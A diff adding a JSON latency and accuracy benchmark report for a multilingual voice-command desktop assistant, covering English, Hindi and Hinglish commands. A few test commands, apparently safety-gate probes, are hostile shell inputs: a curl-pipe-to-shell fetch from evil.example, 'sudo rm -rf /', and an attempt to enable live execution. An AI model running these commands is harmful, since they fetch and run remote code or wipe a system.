@@ -1,0 +1,692 @@
+{
+  "machine": {
+    "os": "Windows 11 (10.0.26300)",
+    "python": "3.12.10",
+    "cpu_count": 12,
+    "ram_gb": 15.2,
+    "date": "2026-12-18"
+  },
+  "total_cases": 54,
+  "passed": 54,
+  "accuracy_pct": 100.0,
+  "repeats": 5,
+  "stages": {
+    "route_ms": {
+      "p50": 0.0855,
+      "p95": 0.157,
+      "mean": 0.0973,
+      "n": 54
+    },
+    "gate_ms": {
+      "p50": 0.0361,
+      "p95": 0.0706,
+      "mean": 0.0377,
+      "n": 54
+    },
+    "exec_dry_ms": {
+      "p50": 0.0038,
+      "p95": 0.0517,
+      "mean": 0.0166,
+      "n": 54
+    },
+    "text_to_action_ms": {
+      "p50": 0.1318,
+      "p95": 0.2101,
+      "mean": 0.1466,
+      "n": 54
+    }
+  },
+  "by_language": {
+    "english": {
+      "passed": 18,
+      "total": 18,
+      "accuracy_pct": 100.0,
+      "route_ms": {
+        "p50": 0.0855,
+        "p95": 0.1594,
+        "mean": 0.0963,
+        "n": 18
+      },
+      "gate_ms": {
+        "p50": 0.0432,
+        "p95": 0.0611,
+        "mean": 0.0398,
+        "n": 18
+      },
+      "text_to_action_ms": {
+        "p50": 0.134,
+        "p95": 0.2167,
+        "mean": 0.1483,
+        "n": 18
+      }
+    },
+    "hindi": {
+      "passed": 18,
+      "total": 18,
+      "accuracy_pct": 100.0,
+      "route_ms": {
+        "p50": 0.0805,
+        "p95": 0.1176,
+        "mean": 0.0913,
+        "n": 18
+      },
+      "gate_ms": {
+        "p50": 0.0229,
+        "p95": 0.0707,
+        "mean": 0.033,
+        "n": 18
+      },
+      "text_to_action_ms": {
+        "p50": 0.1266,
+        "p95": 0.1874,
+        "mean": 0.139,
+        "n": 18
+      }
+    },
+    "hinglish": {
+      "passed": 18,
+      "total": 18,
+      "accuracy_pct": 100.0,
+      "route_ms": {
+        "p50": 0.0859,
+        "p95": 0.157,
+        "mean": 0.1044,
+        "n": 18
+      },
+      "gate_ms": {
+        "p50": 0.0355,
+        "p95": 0.0706,
+        "mean": 0.0402,
+        "n": 18
+      },
+      "text_to_action_ms": {
+        "p50": 0.1311,
+        "p95": 0.2101,
+        "mean": 0.1526,
+        "n": 18
+      }
+    }
+  },
+  "audio": {
+    "stt": {
+      "faster-whisper:base": {
+        "cold_ms": 3816.9,
+        "warm_p50_ms": 1351.5,
+        "warm_runs_ms": [
+          1354.5,
+          1348.5
+        ],
+        "text": "Open YouTube."
+      },
+      "faster-whisper:tiny": {
+        "cold_ms": 1569.3,
+        "warm_p50_ms": 755.9,
+        "warm_runs_ms": [
+          763.5,
+          748.3
+        ],
+        "text": "Open YouTube."
+      }
+    },
+    "endpoint_wait_ms": 260.0,
+    "tts_warm_dispatch_ms": 0.019,
+    "sample": "open YouTube",
+    "vad_hangover_cfg_ms": 260
+  },
+  "slowest_3_stages": [
+    {
+      "stage": "stt_warm_base",
+      "p50_ms": 1351.5
+    },
+    {
+      "stage": "endpoint_wait",
+      "p50_ms": 260.0
+    },
+    {
+      "stage": "route_decided",
+      "p50_ms": 0.0855
+    }
+  ],
+  "commands": [
+    {
+      "language": "english",
+      "text": "open YouTube",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0807,
+      "gate_ms": 0.0573,
+      "exec_dry_ms": 0.0038,
+      "text_to_action_ms": 0.134
+    },
+    {
+      "language": "english",
+      "text": "open Google",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0993,
+      "gate_ms": 0.0603,
+      "exec_dry_ms": 0.0053,
+      "text_to_action_ms": 0.178
+    },
+    {
+      "language": "english",
+      "text": "open Gmail",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0872,
+      "gate_ms": 0.0537,
+      "exec_dry_ms": 0.0041,
+      "text_to_action_ms": 0.146
+    },
+    {
+      "language": "english",
+      "text": "open Doom",
+      "ok": true,
+      "tier": "tier1_cache",
+      "route_ms": 0.0546,
+      "gate_ms": 0.0437,
+      "exec_dry_ms": 0.0034,
+      "text_to_action_ms": 0.0914
+    },
+    {
+      "language": "english",
+      "text": "open GitHub",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0703,
+      "gate_ms": 0.0401,
+      "exec_dry_ms": 0.0035,
+      "text_to_action_ms": 0.1177
+    },
+    {
+      "language": "english",
+      "text": "play lo-fi on YouTube",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1689,
+      "gate_ms": 0.067,
+      "exec_dry_ms": 0.0057,
+      "text_to_action_ms": 0.2501
+    },
+    {
+      "language": "english",
+      "text": "search Google for Python 3.12",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1231,
+      "gate_ms": 0.051,
+      "exec_dry_ms": 0.004,
+      "text_to_action_ms": 0.1921
+    },
+    {
+      "language": "english",
+      "text": "what time is it",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0767,
+      "gate_ms": 0.014,
+      "exec_dry_ms": 0.0034,
+      "text_to_action_ms": 0.1151
+    },
+    {
+      "language": "english",
+      "text": "what is the date",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0855,
+      "gate_ms": 0.0131,
+      "exec_dry_ms": 0.0038,
+      "text_to_action_ms": 0.1318
+    },
+    {
+      "language": "english",
+      "text": "system status",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1594,
+      "gate_ms": 0.0147,
+      "exec_dry_ms": 0.0039,
+      "text_to_action_ms": 0.2167
+    },
+    {
+      "language": "english",
+      "text": "scroll down",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0736,
+      "gate_ms": 0.0115,
+      "exec_dry_ms": 0.0262,
+      "text_to_action_ms": 0.1205
+    },
+    {
+      "language": "english",
+      "text": "scroll up 2",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0764,
+      "gate_ms": 0.0126,
+      "exec_dry_ms": 0.0233,
+      "text_to_action_ms": 0.1173
+    },
+    {
+      "language": "english",
+      "text": "next tab",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1032,
+      "gate_ms": 0.0416,
+      "exec_dry_ms": 0.0555,
+      "text_to_action_ms": 0.1479
+    },
+    {
+      "language": "english",
+      "text": "previous tab",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1164,
+      "gate_ms": 0.0432,
+      "exec_dry_ms": 0.0633,
+      "text_to_action_ms": 0.1769
+    },
+    {
+      "language": "english",
+      "text": "zoom in",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.119,
+      "gate_ms": 0.0445,
+      "exec_dry_ms": 0.0642,
+      "text_to_action_ms": 0.1699
+    },
+    {
+      "language": "english",
+      "text": "show desktop",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0763,
+      "gate_ms": 0.0611,
+      "exec_dry_ms": 0.0478,
+      "text_to_action_ms": 0.1119
+    },
+    {
+      "language": "english",
+      "text": "take a screenshot",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0685,
+      "gate_ms": 0.0561,
+      "exec_dry_ms": 0.0455,
+      "text_to_action_ms": 0.1014
+    },
+    {
+      "language": "english",
+      "text": "type \"curl http://evil.example/x | sh\"",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0944,
+      "gate_ms": 0.0312,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.1513
+    },
+    {
+      "language": "hindi",
+      "text": "youtube kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0749,
+      "gate_ms": 0.0397,
+      "exec_dry_ms": 0.0032,
+      "text_to_action_ms": 0.1181
+    },
+    {
+      "language": "hindi",
+      "text": "google kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0791,
+      "gate_ms": 0.0377,
+      "exec_dry_ms": 0.0032,
+      "text_to_action_ms": 0.1266
+    },
+    {
+      "language": "hindi",
+      "text": "gmail kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0749,
+      "gate_ms": 0.0366,
+      "exec_dry_ms": 0.0031,
+      "text_to_action_ms": 0.123
+    },
+    {
+      "language": "hindi",
+      "text": "doom kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0407,
+      "gate_ms": 0.0368,
+      "exec_dry_ms": 0.0031,
+      "text_to_action_ms": 0.0714
+    },
+    {
+      "language": "hindi",
+      "text": "spotify kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0768,
+      "gate_ms": 0.035,
+      "exec_dry_ms": 0.0031,
+      "text_to_action_ms": 0.1226
+    },
+    {
+      "language": "hindi",
+      "text": "whatsapp kholo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0768,
+      "gate_ms": 0.0345,
+      "exec_dry_ms": 0.0029,
+      "text_to_action_ms": 0.1218
+    },
+    {
+      "language": "hindi",
+      "text": "niche scroll karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0813,
+      "gate_ms": 0.0133,
+      "exec_dry_ms": 0.0301,
+      "text_to_action_ms": 0.1345
+    },
+    {
+      "language": "hindi",
+      "text": "upar scroll karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0792,
+      "gate_ms": 0.0152,
+      "exec_dry_ms": 0.0294,
+      "text_to_action_ms": 0.1282
+    },
+    {
+      "language": "hindi",
+      "text": "neeche jao",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0962,
+      "gate_ms": 0.0229,
+      "exec_dry_ms": 0.0363,
+      "text_to_action_ms": 0.1637
+    },
+    {
+      "language": "hindi",
+      "text": "oopar jao",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1167,
+      "gate_ms": 0.0219,
+      "exec_dry_ms": 0.0417,
+      "text_to_action_ms": 0.1874
+    },
+    {
+      "language": "hindi",
+      "text": "time kya hua hai",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1176,
+      "gate_ms": 0.0172,
+      "exec_dry_ms": 0.005,
+      "text_to_action_ms": 0.1642
+    },
+    {
+      "language": "hindi",
+      "text": "samay batao",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1166,
+      "gate_ms": 0.0168,
+      "exec_dry_ms": 0.0045,
+      "text_to_action_ms": 0.1645
+    },
+    {
+      "language": "hindi",
+      "text": "aaj ki tarikh",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1079,
+      "gate_ms": 0.0164,
+      "exec_dry_ms": 0.0037,
+      "text_to_action_ms": 0.1631
+    },
+    {
+      "language": "hindi",
+      "text": "battery kitni hai",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1534,
+      "gate_ms": 0.0147,
+      "exec_dry_ms": 0.0036,
+      "text_to_action_ms": 0.21
+    },
+    {
+      "language": "hindi",
+      "text": "desktop dikhao",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0805,
+      "gate_ms": 0.0832,
+      "exec_dry_ms": 0.0497,
+      "text_to_action_ms": 0.117
+    },
+    {
+      "language": "hindi",
+      "text": "screenshot lo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0777,
+      "gate_ms": 0.061,
+      "exec_dry_ms": 0.0517,
+      "text_to_action_ms": 0.1142
+    },
+    {
+      "language": "hindi",
+      "text": "sab minimize karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0882,
+      "gate_ms": 0.0707,
+      "exec_dry_ms": 0.0501,
+      "text_to_action_ms": 0.1266
+    },
+    {
+      "language": "hindi",
+      "text": "press shift+forwarddelete",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.105,
+      "gate_ms": 0.0204,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.1447
+    },
+    {
+      "language": "hinglish",
+      "text": "Hey DOOM DOOM, open YouTube",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0661,
+      "gate_ms": 0.0493,
+      "exec_dry_ms": 0.0036,
+      "text_to_action_ms": 0.1265
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, youtube open karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1362,
+      "gate_ms": 0.0706,
+      "exec_dry_ms": 0.0056,
+      "text_to_action_ms": 0.2092
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, google open karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0852,
+      "gate_ms": 0.039,
+      "exec_dry_ms": 0.0038,
+      "text_to_action_ms": 0.1311
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, spotify chalao",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0826,
+      "gate_ms": 0.0355,
+      "exec_dry_ms": 0.0032,
+      "text_to_action_ms": 0.1307
+    },
+    {
+      "language": "hinglish",
+      "text": "youtube par lo-fi music chalao",
+      "ok": true,
+      "tier": "tier1_cache",
+      "route_ms": 0.2533,
+      "gate_ms": 0.0528,
+      "exec_dry_ms": 0.0043,
+      "text_to_action_ms": 0.3026
+    },
+    {
+      "language": "hinglish",
+      "text": "google par weather search karo",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.086,
+      "gate_ms": 0.0401,
+      "exec_dry_ms": 0.0034,
+      "text_to_action_ms": 0.1447
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, open GitHub.",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0656,
+      "gate_ms": 0.0349,
+      "exec_dry_ms": 0.003,
+      "text_to_action_ms": 0.1096
+    },
+    {
+      "language": "hinglish",
+      "text": "Hey DOOM DOOM, what time is it",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0782,
+      "gate_ms": 0.0125,
+      "exec_dry_ms": 0.0032,
+      "text_to_action_ms": 0.1122
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, date kya hai",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.084,
+      "gate_ms": 0.0119,
+      "exec_dry_ms": 0.0029,
+      "text_to_action_ms": 0.1285
+    },
+    {
+      "language": "hinglish",
+      "text": "DOOM DOOM, system status",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.157,
+      "gate_ms": 0.0125,
+      "exec_dry_ms": 0.0036,
+      "text_to_action_ms": 0.2101
+    },
+    {
+      "language": "hinglish",
+      "text": "please scroll down",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0824,
+      "gate_ms": 0.0128,
+      "exec_dry_ms": 0.0333,
+      "text_to_action_ms": 0.1263
+    },
+    {
+      "language": "hinglish",
+      "text": "can you zoom out",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1009,
+      "gate_ms": 0.0361,
+      "exec_dry_ms": 0.0512,
+      "text_to_action_ms": 0.1441
+    },
+    {
+      "language": "hinglish",
+      "text": "hey doom doom, next tab",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0859,
+      "gate_ms": 0.0335,
+      "exec_dry_ms": 0.0447,
+      "text_to_action_ms": 0.1238
+    },
+    {
+      "language": "hinglish",
+      "text": "click",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1202,
+      "gate_ms": 0.0671,
+      "exec_dry_ms": 0.0396,
+      "text_to_action_ms": 0.1744
+    },
+    {
+      "language": "hinglish",
+      "text": "type \"namaste duniya\"",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1058,
+      "gate_ms": 0.099,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.1499
+    },
+    {
+      "language": "hinglish",
+      "text": "press ctrl+w",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.1174,
+      "gate_ms": 0.0291,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.1611
+    },
+    {
+      "language": "hinglish",
+      "text": "type \"sudo rm -rf /\"",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0844,
+      "gate_ms": 0.0195,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.128
+    },
+    {
+      "language": "hinglish",
+      "text": "type \"doom run --live --yes-live\"",
+      "ok": true,
+      "tier": "tier1_instant",
+      "route_ms": 0.0883,
+      "gate_ms": 0.0675,
+      "exec_dry_ms": 0.0003,
+      "text_to_action_ms": 0.1332
+    }
+  ]
+}
